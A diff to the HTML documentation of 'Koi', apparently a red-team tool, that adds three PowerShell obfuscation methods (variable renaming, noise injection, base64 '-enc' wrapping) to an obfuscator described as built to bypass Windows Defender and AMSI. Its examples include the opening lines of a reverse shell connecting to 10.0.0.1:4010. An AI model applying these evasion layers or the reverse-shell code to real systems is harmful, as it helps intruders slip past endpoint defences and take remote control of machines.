@@ -560,6 +560,39 @@
 </li>
         
           <li class="md-nav__item">
+  <a href="#5-variable-renaming-variable" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        5. Variable Renaming (variable)
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#6-noise-injection-bullshit" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        6. Noise Injection (bullshit)
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#7-base64-full-encoding-base64" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        7. Base64 Full Encoding (base64)
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
   <a href="#a-bit-of-practice" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -1276,6 +1309,39 @@
 </li>
         
           <li class="md-nav__item">
+  <a href="#5-variable-renaming-variable" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        5. Variable Renaming (variable)
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#6-noise-injection-bullshit" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        6. Noise Injection (bullshit)
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
+  <a href="#7-base64-full-encoding-base64" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        7. Base64 Full Encoding (base64)
+      
+    </span>
+  </a>
+  
+</li>
+        
+          <li class="md-nav__item">
   <a href="#a-bit-of-practice" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -1434,7 +1500,7 @@
 <p><img alt="you need to select your interface" src="../assets/images/obfuscator_intro.png" /></p>
 <p>Once done, you will get a similar menu to select either a Linux or a Windows payload.</p>
 <h3 id="for-windows">For Windows</h3>
-<p>The obfuscator has been made originally to bypass modern security solutions like Windows Defender (AMSI). You will be presented with <code>4</code> methods, and here I will have to go a little bit on the details.</p>
+<p>The obfuscator has been made originally to bypass modern security solutions like Windows Defender (AMSI). You will be presented with <code>7</code> methods, and here I will have to go a little bit on the details.</p>
 <hr />
 <h4 id="1-hexadecimal-encoding-hex">1. Hexadecimal Encoding (<code>hex</code>)</h4>
 <p>This method hunts down all plain text strings enclosed in single quotes within your payload and converts them into an array of hexadecimal bytes. </p>
@@ -1480,6 +1546,45 @@
     <div class="highlight"><pre><span></span><code><span class="p">$(</span><span class="nv">$k4732</span><span class="p">=</span><span class="n">142</span><span class="p">;</span><span class="nv">$b</span><span class="p">=</span><span class="no">[byte[]]</span><span class="p">(</span><span class="n">0xca</span><span class="p">,</span><span class="n">0x99</span><span class="p">,</span><span class="n">0x9b</span><span class="p">,</span><span class="n">0x92</span><span class="p">...);</span><span class="n">-join</span><span class="p">(</span><span class="nv">$b</span><span class="p">|%{</span><span class="no">[char]</span><span class="p">(</span><span class="nv">$_</span><span class="o">-bxor</span><span class="nv">$k4732</span><span class="p">)}))</span>
 </code></pre></div></li>
 </ul>
+<h4 id="5-variable-renaming-variable">5. Variable Renaming (<code>variable</code>)</h4>
+<p>This method randomizes all user-defined variable names so they reveal nothing about the script's intent.</p>
+<ul>
+<li><strong>How it works:</strong> Koi scans the payload for PowerShell variables, skips reserved ones (<code>$_</code>, <code>$true</code>, <code>$env</code>, etc.), and replaces every other variable name with a random alphanumeric identifier. All references are renamed consistently.</li>
+<li><strong>Before:</strong>
+    <div class="highlight"><pre><span></span><code><span class="nv">$client</span> <span class="p">=</span> <span class="nb">New-Object</span> <span class="n">Net</span><span class="p">.</span><span class="n">Sockets</span><span class="p">.</span><span class="n">TCPClient</span><span class="p">(</span><span class="s1">&#39;10.0.0.1&#39;</span><span class="p">,</span> <span class="n">4010</span><span class="p">)</span>
+<span class="nv">$stream</span> <span class="p">=</span> <span class="nv">$client</span><span class="p">.</span><span class="n">GetStream</span><span class="p">()</span>
+</code></pre></div></li>
+<li><strong>After (Randomly generated):</strong>
+    <div class="highlight"><pre><span></span><code><span class="nv">$hR4mKx2q</span> <span class="p">=</span> <span class="nb">New-Object</span> <span class="n">Net</span><span class="p">.</span><span class="n">Sockets</span><span class="p">.</span><span class="n">TCPClient</span><span class="p">(</span><span class="s1">&#39;10.0.0.1&#39;</span><span class="p">,</span> <span class="n">4010</span><span class="p">)</span>
+<span class="nv">$pWn8Lz1v</span> <span class="p">=</span> <span class="nv">$hR4mKx2q</span><span class="p">.</span><span class="n">GetStream</span><span class="p">()</span>
+</code></pre></div></li>
+</ul>
+<h4 id="6-noise-injection-bullshit">6. Noise Injection (<code>bullshit</code>)</h4>
+<p>Pads the payload with random no-op statements to inflate entropy and break static pattern matching.</p>
+<ul>
+<li><strong>How it works:</strong> At every semicolon boundary (outside strings and nested expressions), Koi injects a chain of harmless PowerShell statements: empty script blocks <code>&amp;{}</code>, empty sub-expressions <code>$()</code>, null assignments and void casts. The payload logic is unchanged but its signature is completely different.</li>
+<li><strong>Before:</strong>
+    <div class="highlight"><pre><span></span><code><span class="nv">$x</span> <span class="p">=</span> <span class="s1">&#39;hello&#39;</span><span class="p">;</span><span class="nb">Write-Host</span> <span class="nv">$x</span>
+</code></pre></div></li>
+<li><strong>After (Randomly generated):</strong>
+    <div class="highlight"><pre><span></span><code><span class="nv">$x</span> <span class="p">=</span> <span class="s1">&#39;hello&#39;</span><span class="p">;&amp;{};</span><span class="nv">$dKxmR</span><span class="p">=</span><span class="nv">$null</span><span class="p">;$();</span><span class="no">[void]</span><span class="nv">$tPqWn</span><span class="p">;</span><span class="nb">Write-Host</span> <span class="nv">$x</span>
+</code></pre></div></li>
+</ul>
+<h4 id="7-base64-full-encoding-base64">7. Base64 Full Encoding (<code>base64</code>)</h4>
+<p>Wraps the entire payload into a single encoded block. This is a terminal layer: nothing can be chained after it.</p>
+<ul>
+<li><strong>How it works:</strong> The payload is encoded as UTF-16LE then base64, and passed to <code>powershell -enc</code>. The resulting command is a single opaque string with no cleartext tokens at all.</li>
+<li><strong>Before:</strong>
+    <div class="highlight"><pre><span></span><code><span class="nb">Write-Host</span> <span class="s1">&#39;hello&#39;</span>
+</code></pre></div></li>
+<li><strong>After:</strong>
+    <div class="highlight"><pre><span></span><code><span class="n">powershell</span> <span class="n">-enc</span> <span class="n">VwByAGkAdABlAC0ASABvAHMAdAAgACcAaABlAGwAbABvACcA</span>
+</code></pre></div></li>
+</ul>
+<div class="admonition warning">
+<p class="admonition-title">Base64 is a final layer</p>
+<p>Once applied, the payload is a <code>powershell -enc</code> blob. No further obfuscation technique can be chained on top of it. The obfuscator marks it as <code>[FINAL]</code> for that reason.</p>
+</div>
 <hr />
 <h4 id="a-bit-of-practice">A bit of practice</h4>
 <p>You can combine these methods ! </p>
@@ -1640,10 +1745,14 @@ This payload is the classic common powershell reverse shell. Defender instantly 
 <h2 id="last-words">Last words</h2>
 <div class="admonition warning">
 <p class="admonition-title">Payloads can break</p>
-<p>Obfuscation comes with a limit. the way Koi works is by sending probes to it's shell, waiting for a signature response, so it can determine if he's dealing with Windows or Linux.</p>
+<p>Obfuscation comes with a limit. The way Koi works is by sending probes to its shell, waiting for a signature response, so it can determine if it's dealing with Windows or Linux.</p>
 <p>If your payload is obfuscated too much, the probe might not recognize the OS, in the best scenario.</p>
 <p>In the worst scenario, you might completely break the code and make the payload unreadable at all.</p>
-<p>So experiment as you wish, but keep that in mind</p>
+<p>So experiment as you wish, but keep that in mind.</p>
+</div>
+<div class="admonition note">
+<p class="admonition-title">Chain stability</p>
+<p>All 13699 possible technique permutations (every ordering of 1 to 7 methods) have been tested and validated. Techniques are designed to compose safely: <code>syntax</code>, <code>hex</code>, <code>format</code>, <code>xor</code>, <code>variable</code> and <code>bullshit</code> can be stacked in any order without breaking the payload. Only <code>base64</code> must come last.</p>
 </div>
 
 
